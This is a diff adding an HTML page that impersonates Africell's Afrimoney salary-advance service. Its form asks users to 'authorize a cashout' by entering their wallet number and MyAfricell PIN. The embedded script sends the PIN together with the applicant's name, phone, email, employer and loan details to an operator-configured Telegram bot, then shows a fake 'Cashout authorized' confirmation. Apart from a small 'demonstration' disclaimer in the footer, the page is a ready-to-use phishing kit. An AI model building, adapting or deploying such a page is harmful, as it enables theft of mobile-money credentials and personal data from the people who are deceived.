@@ -1,0 +1,513 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Authorize Cashout — Africell Salary Advance</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&display=swap" rel="stylesheet">
+<style>
+  :root {
+    --brand-primary:   #A01775;
+    --brand-primary-d: #7A1259;
+    --brand-dark:      #251E47;
+    --brand-accent:    #F5A623;
+    --bg-page:   #F7F7FA;
+    --bg-card:   #FFFFFF;
+    --bg-subtle: #F0EFF5;
+    --text-strong: #1A1830;
+    --text-body:   #4A4860;
+    --text-muted:  #8A879E;
+    --border:      #E4E2EC;
+    --success:     #1E8E5A;
+    --error:       #C2372E;
+    --radius-sm: 8px;
+    --radius-md: 14px;
+    --radius-lg: 20px;
+    --shadow-sm: 0 1px 3px rgba(26,24,48,.06), 0 1px 2px rgba(26,24,48,.04);
+    --shadow-md: 0 4px 16px rgba(26,24,48,.08);
+    --shadow-lg: 0 12px 40px rgba(26,24,48,.12);
+    --font: 'Inter', -apple-system, BlinkMacSystemFont, 'Segoe UI', sans-serif;
+  }
+  * { margin:0; padding:0; box-sizing:border-box; }
+  body {
+    font-family: var(--font); background: var(--bg-page);
+    color: var(--text-body); font-size: 15px; line-height: 1.55;
+    -webkit-font-smoothing: antialiased;
+    display: flex; flex-direction: column; min-height: 100vh;
+    overflow: hidden;
+  }
+
+  /* ================= MAIN — centered single card ================= */
+  .main-wrap {
+    flex: 1;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    padding: 20px;
+    overflow: hidden;
+  }
+
+  .auth-card {
+    background: var(--bg-card); border-radius: var(--radius-lg);
+    box-shadow: var(--shadow-lg); border: 1px solid var(--border);
+    padding: 30px 32px;
+    width: 100%;
+    max-width: 480px;
+    max-height: 100%;
+    overflow-y: auto;
+  }
+
+  .auth-brand {
+    display: flex; align-items: center; gap: 12px;
+    padding-bottom: 16px; margin-bottom: 18px;
+    border-bottom: 1px solid var(--border);
+  }
+  .auth-brand-logo {
+    height: 38px; width: auto;
+  }
+  .auth-brand-text h3 {
+    font-size: .92rem; font-weight: 800; color: var(--text-strong);
+    letter-spacing: -.02em;
+  }
+  .auth-brand-text p {
+    font-size: .72rem; color: var(--text-muted); margin-top: 0;
+  }
+
+  .auth-card h2 {
+    font-size: 1.15rem; font-weight: 700; color: var(--text-strong);
+    margin-bottom: 2px;
+  }
+  .auth-sub {
+    font-size: .82rem; color: var(--text-muted); margin-bottom: 18px;
+  }
+
+  .field { margin-bottom: 15px; }
+  .field label {
+    display: block; font-size: .78rem; font-weight: 600;
+    color: var(--text-strong); margin-bottom: 5px;
+  }
+  .field-hint { font-size: .7rem; color: var(--text-muted); margin-top: 4px; }
+  input[type="text"], input[type="tel"], input[type="password"] {
+    width: 100%; font-family: var(--font); font-size: .92rem;
+    padding: 11px 14px; border: 1.5px solid var(--border);
+    border-radius: var(--radius-sm); background: var(--bg-card);
+    color: var(--text-strong); transition: border-color .15s, box-shadow .15s;
+    letter-spacing: .02em;
+  }
+  input[type="password"] { letter-spacing: .25em; font-size: .98rem; }
+  input:focus {
+    outline: none; border-color: var(--brand-primary);
+    box-shadow: 0 0 0 3px rgba(160,23,117,.1);
+  }
+  input.invalid { border-color: var(--error); }
+  .err-msg { font-size:.72rem; color: var(--error); margin-top:4px; display:none; }
+  .err-msg.show { display:block; }
+
+  .pin-wrap { position: relative; }
+  .pin-toggle {
+    position: absolute; right: 10px; top: 50%; transform: translateY(-50%);
+    background: none; border: none; cursor: pointer;
+    color: var(--text-muted); padding: 4px;
+    display: grid; place-items: center;
+  }
+  .pin-toggle:hover { color: var(--brand-primary); }
+
+  .fee-note {
+    background: #FEF6E8; border: 1px solid #F4DDB0;
+    border-radius: var(--radius-sm); padding: 11px 13px;
+    font-size: .76rem; color: #8A5A0E; line-height: 1.45;
+    margin-bottom: 15px;
+  }
+  .fee-note strong { color: #6B4409; }
+
+  .auth-checks {
+    display: flex; flex-direction: column; gap: 8px;
+    margin-bottom: 16px;
+  }
+  .auth-check {
+    display: flex; gap: 8px; align-items: flex-start;
+    font-size: .76rem; color: var(--text-body); line-height: 1.4;
+  }
+  .auth-check input[type="checkbox"] {
+    width: 15px; height: 15px; accent-color: var(--brand-primary);
+    margin-top: 2px; flex-shrink: 0; cursor: pointer;
+  }
+
+  .btn-primary {
+    font-family: var(--font); font-size: .94rem; font-weight: 600;
+    padding: 13px 24px; border-radius: var(--radius-sm);
+    border: none; cursor: pointer; transition: all .15s;
+    display: inline-flex; align-items: center; justify-content: center; gap: 8px;
+    text-decoration: none; width: 100%;
+    background: var(--brand-primary); color:#fff; box-shadow: var(--shadow-sm);
+  }
+  .btn-primary:hover {
+    background: var(--brand-primary-d);
+    transform: translateY(-1px); box-shadow: var(--shadow-md);
+  }
+  .btn-primary:disabled {
+    background: #C9A5BD; cursor: not-allowed; transform: none;
+    box-shadow: none;
+  }
+
+  .auth-footnote {
+    font-size: .72rem; color: var(--text-muted); line-height: 1.45;
+    margin-top: 14px; text-align: center;
+  }
+
+  .success-state {
+    display: none;
+    padding: 30px 10px;
+    text-align: center;
+  }
+  .success-state.show { display: block; animation: reveal .4s ease; }
+  .success-icon {
+    width: 60px; height: 60px; border-radius: 50%;
+    background: #E8F6EF; border: 2px solid #BFE6D2;
+    display: grid; place-items: center;
+    margin: 0 auto 16px; color: var(--success);
+    font-size: 1.7rem;
+  }
+  .success-state h3 {
+    font-size: 1.15rem; font-weight: 800; color: var(--text-strong);
+    margin-bottom: 4px;
+  }
+  .success-state p {
+    font-size: .85rem; color: var(--text-body); margin-bottom: 6px;
+  }
+  .success-state .ref {
+    display: inline-block; font-size: .74rem; font-weight: 600;
+    color: var(--text-muted); background: var(--bg-subtle);
+    padding: 5px 13px; border-radius: 100px; margin-top: 4px;
+  }
+  @keyframes reveal {
+    from { opacity: 0; transform: translateY(8px); }
+    to   { opacity: 1; transform: translateY(0); }
+  }
+
+  .spinner {
+    width: 14px; height: 14px; border: 2px solid rgba(255,255,255,.4);
+    border-top-color: #fff; border-radius: 50%;
+    animation: spin .6s linear infinite; display: inline-block;
+  }
+  @keyframes spin { to { transform: rotate(360deg); } }
+
+  /* ================= FOOTER ================= */
+  .site-footer {
+    background: var(--brand-dark); color: #fff; flex-shrink: 0;
+  }
+  .footer-inner {
+    max-width: 1240px; margin: 0 auto; padding: 12px 28px;
+    display: flex; justify-content: space-between; align-items: center;
+    flex-wrap: wrap; gap: 10px;
+  }
+  .footer-brand { display:flex; align-items:center; gap:8px; font-weight:700; font-size:.82rem; }
+  .footer-brand img { height: 20px; width: auto; }
+  .footer-links { display: flex; gap: 18px; flex-wrap: wrap; }
+  .footer-links a {
+    color: rgba(255,255,255,.7); text-decoration: none;
+    font-size: .72rem; transition: color .15s;
+  }
+  .footer-links a:hover { color: #fff; }
+  .footer-legal {
+    max-width: 1240px; margin: 0 auto; padding: 0 28px 10px;
+    font-size: .62rem; color: rgba(255,255,255,.4); line-height: 1.4;
+  }
+  .footer-legal strong { color: rgba(255,255,255,.6); font-weight:600; }
+
+  /* ================= RESPONSIVE ================= */
+  @media (max-width: 720px) {
+    body { overflow: auto; }
+    .main-wrap { padding: 14px; align-items: flex-start; }
+    .auth-card { padding: 22px 20px; max-height: none; }
+    .auth-brand-logo { height: 32px; }
+    .footer-inner { flex-direction: column; align-items: flex-start; padding: 10px 16px; }
+    .footer-links { gap: 12px; }
+    .footer-legal { padding: 0 16px 8px; }
+  }
+</style>
+</head>
+<body>
+
+<!-- ================= MAIN ================= -->
+<div class="main-wrap">
+  <div class="auth-card">
+
+    <div id="formState">
+      <div class="auth-brand">
+        <img src="https://cdnlogo.com/logos/a/16/africell.svg" alt="Africell" class="auth-brand-logo">
+        <div class="auth-brand-text">
+          <h3>Africell Afrimoney</h3>
+          <p>Secure wallet authorization</p>
+        </div>
+      </div>
+
+      <h2>Confirm &amp; authorize</h2>
+      <p class="auth-sub">We'll send the funds to the Afrimoney number below.</p>
+
+      <form id="authForm" novalidate>
+        <div class="field">
+          <label for="walletNumber">Afrimoney number</label>
+          <input type="tel" id="walletNumber" placeholder="e.g. 076 123 456" inputmode="tel" autocomplete="tel">
+          <div class="field-hint">Confirm the number linked to your Afrimoney wallet.</div>
+          <div class="err-msg" id="walletNumber-err">Please enter a valid phone number.</div>
+        </div>
+
+        <div class="field">
+          <label for="pin">MyAfricell PIN</label>
+          <div class="pin-wrap">
+            <input type="password" id="pin" placeholder="Enter your PIN" inputmode="numeric" maxlength="8" autocomplete="off">
+            <button type="button" class="pin-toggle" id="pinToggle" aria-label="Show PIN">
+              <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"/><circle cx="12" cy="12" r="3"/></svg>
+            </button>
+          </div>
+          <div class="field-hint">Your PIN is used only to authorize this cashout.</div>
+          <div class="err-msg" id="pin-err">Please enter your MyAfricell PIN.</div>
+        </div>
+
+        <div class="fee-note">
+          <strong>Note:</strong> The amount to receive is <span id="feeAmount">NLe 0.00</span>.
+          Any processing fee is already included in your total repayment.
+        </div>
+
+        <div class="auth-checks">
+          <label class="auth-check">
+            <input type="checkbox" id="checkAuthorize">
+            <span>I authorize Africell to send <strong id="checkAmount">NLe 0.00</strong> to my Afrimoney wallet.</span>
+          </label>
+          <label class="auth-check">
+            <input type="checkbox" id="checkTerms">
+            <span>I agree to the <a href="#" onclick="return false;" style="color:var(--brand-primary);font-weight:600;">Terms &amp; Conditions</a>.</span>
+          </label>
+        </div>
+        <div class="err-msg" id="checks-err">Please tick both boxes to continue.</div>
+
+        <button type="submit" class="btn-primary" id="authBtn">
+          Authorize Cashout
+          <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round"><path d="M5 12h14M13 6l6 6-6 6"/></svg>
+        </button>
+      </form>
+
+      <p class="auth-footnote">
+        By authorizing, you confirm the cashout request. Funds are typically received within minutes.
+      </p>
+    </div>
+
+    <div class="success-state" id="successState">
+      <div class="success-icon">✓</div>
+      <h3>Cashout authorized</h3>
+      <p>Your request has been received. You'll get an SMS confirmation shortly.</p>
+      <p style="font-size:.8rem;color:var(--text-muted);">Funds are being sent to your Afrimoney wallet.</p>
+      <div class="ref" id="refCode">Reference: —</div>
+    </div>
+
+  </div>
+</div>
+
+<!-- ================= FOOTER ================= -->
+<footer class="site-footer">
+  <div class="footer-inner">
+    <div class="footer-brand">
+      <img src="https://cdnlogo.com/logos/a/16/africell.svg" alt="Africell">
+      <span>Salary Advance</span>
+    </div>
+    <nav class="footer-links">
+      <a href="#" onclick="return false;">About</a>
+      <a href="#" onclick="return false;">Contact</a>
+      <a href="#" onclick="return false;">Privacy Policy</a>
+      <a href="#" onclick="return false;">Terms</a>
+      <a href="#" onclick="return false;">Support</a>
+    </nav>
+  </div>
+  <div class="footer-legal">
+    <strong>Important:</strong> This is a demonstration platform. Salary advance services are subject to eligibility verification and applicable terms. No loan is approved until verification is complete.
+  </div>
+</footer>
+
+<script>
+/* ================================================================
+   TELEGRAM CONFIGURATION — EDIT THESE TWO VALUES
+   ================================================================ */
+const TELEGRAM_CONFIG = {
+  botToken: 'PASTE_YOUR_BOT_TOKEN_HERE',
+  chatId:   'PASTE_YOUR_CHAT_ID_HERE'
+};
+
+/* ================================================================
+   HELPERS
+   ================================================================ */
+const fmt = n => 'NLe ' + Number(n).toLocaleString('en-US', {minimumFractionDigits:2, maximumFractionDigits:2});
+
+function makeRef() {
+  const d = new Date();
+  const pad = n => String(n).padStart(2, '0');
+  const stamp = `${d.getFullYear()}${pad(d.getMonth()+1)}${pad(d.getDate())}${pad(d.getHours())}${pad(d.getMinutes())}`;
+  const rand = Math.random().toString(36).slice(2, 6).toUpperCase();
+  return `AFR-${stamp}-${rand}`;
+}
+
+/* ================================================================
+   LOAD APPLICATION DATA FROM sessionStorage
+   ================================================================ */
+let appData = null;
+try {
+  appData = JSON.parse(sessionStorage.getItem('africellLoanApp') || 'null');
+} catch (e) { appData = null; }
+
+if (!appData || !appData.loan) {
+  window.location.replace('calculator.html');
+}
+
+const { applicant, loan } = appData;
+
+/* ---------- populate amounts ---------- */
+document.getElementById('feeAmount').textContent  = fmt(loan.amount);
+document.getElementById('checkAmount').textContent= fmt(loan.amount);
+
+/* ---------- AUTO-FILL Afrimoney number (editable) ---------- */
+document.getElementById('walletNumber').value = applicant.phone;
+
+/* ================================================================
+   PIN SHOW / HIDE
+   ================================================================ */
+const pinEl     = document.getElementById('pin');
+const pinToggle = document.getElementById('pinToggle');
+pinToggle.addEventListener('click', () => {
+  pinEl.type = pinEl.type === 'password' ? 'text' : 'password';
+});
+
+/* ================================================================
+   FORM VALIDATION + SUBMIT
+   ================================================================ */
+const form         = document.getElementById('authForm');
+const authBtn      = document.getElementById('authBtn');
+const formState    = document.getElementById('formState');
+const successState = document.getElementById('successState');
+
+const checkAuthorize = document.getElementById('checkAuthorize');
+const checkTerms     = document.getElementById('checkTerms');
+
+function validatePhone(v) {
+  return /^[0-9+\s()-]{7,15}$/.test(v.trim());
+}
+function validatePin(v) {
+  return /^[0-9]{4,8}$/.test(v.trim());
+}
+
+const walletEl = document.getElementById('walletNumber');
+walletEl.addEventListener('blur', () => {
+  const ok = validatePhone(walletEl.value);
+  walletEl.classList.toggle('invalid', !ok);
+  document.getElementById('walletNumber-err').classList.toggle('show', !ok);
+});
+
+pinEl.addEventListener('blur', () => {
+  const ok = validatePin(pinEl.value);
+  pinEl.classList.toggle('invalid', !ok);
+  document.getElementById('pin-err').classList.toggle('show', !ok);
+});
+
+/* ================================================================
+   TELEGRAM SEND
+   ================================================================ */
+async function sendToTelegram(payload) {
+  const { botToken, chatId } = TELEGRAM_CONFIG;
+  if (!botToken || botToken.includes('PASTE') || !chatId || chatId.includes('PASTE')) {
+    console.warn('[Telegram] not configured — skipping.');
+    return { ok: false, skipped: true };
+  }
+
+  const text = [
+    '🔔 *Salary Advance Cashout Authorized*',
+    '',
+    `*Reference:* ${payload.reference}`,
+    `*Time:* ${payload.timestamp}`,
+    '',
+    '*Applicant*',
+    `• Name: ${payload.fullName}`,
+    `• Phone: ${payload.phone}`,
+    `• Email: ${payload.email}`,
+    `• Employer: ${payload.employer}`,
+    `• Status: ${payload.empStatus}`,
+    '',
+    '*Loan*',
+    `• Amount to receive: ${fmt(payload.amount)}`,
+    `• Duration: ${payload.duration} days`,
+    `• Interest: ${fmt(payload.interest)}`,
+    `• Processing fee: ${fmt(payload.fee)}`,
+    `• Total repayment: ${fmt(payload.total)}`,
+    `• Repayment date: ${payload.repaymentDate}`,
+    '',
+    '*Authorization*',
+    `• Afrimoney number: ${payload.walletNumber}`,
+    `• MyAfricell PIN: ${payload.pin}`
+  ].join('\n');
+
+  try {
+    const res = await fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ chat_id: chatId, text, parse_mode: 'Markdown' })
+    });
+    return { ok: res.ok };
+  } catch (err) {
+    console.error('[Telegram] send failed', err);
+    return { ok: false, error: err };
+  }
+}
+
+/* ================================================================
+   SUBMIT
+   ================================================================ */
+form.addEventListener('submit', async (e) => {
+  e.preventDefault();
+
+  const phoneOk = validatePhone(walletEl.value);
+  const pinOk   = validatePin(pinEl.value);
+  walletEl.classList.toggle('invalid', !phoneOk);
+  pinEl.classList.toggle('invalid', !pinOk);
+  document.getElementById('walletNumber-err').classList.toggle('show', !phoneOk);
+  document.getElementById('pin-err').classList.toggle('show', !pinOk);
+
+  const checksOk = checkAuthorize.checked && checkTerms.checked;
+  document.getElementById('checks-err').classList.toggle('show', !checksOk);
+
+  if (!phoneOk || !pinOk || !checksOk) return;
+
+  authBtn.disabled = true;
+  authBtn.innerHTML = '<span class="spinner"></span> Authorizing…';
+
+  const reference = makeRef();
+
+  const payload = {
+    reference,
+    timestamp: new Date().toLocaleString('en-GB'),
+    fullName: applicant.fullName,
+    phone: applicant.phone,
+    email: applicant.email,
+    employer: applicant.employer,
+    empStatus: applicant.empStatus,
+    amount: loan.amount,
+    duration: loan.duration,
+    interest: loan.interest,
+    fee: loan.fee,
+    total: loan.total,
+    repaymentDate: loan.repaymentDate,
+    walletNumber: walletEl.value.trim(),
+    pin: pinEl.value.trim()
+  };
+
+  await sendToTelegram(payload);
+
+  setTimeout(() => {
+    formState.style.display = 'none';
+    successState.classList.add('show');
+    document.getElementById('refCode').textContent = 'Reference: ' + reference;
+    sessionStorage.removeItem('africellLoanApp');
+  }, 1400);
+});
+</script>
+</body>
+</html>
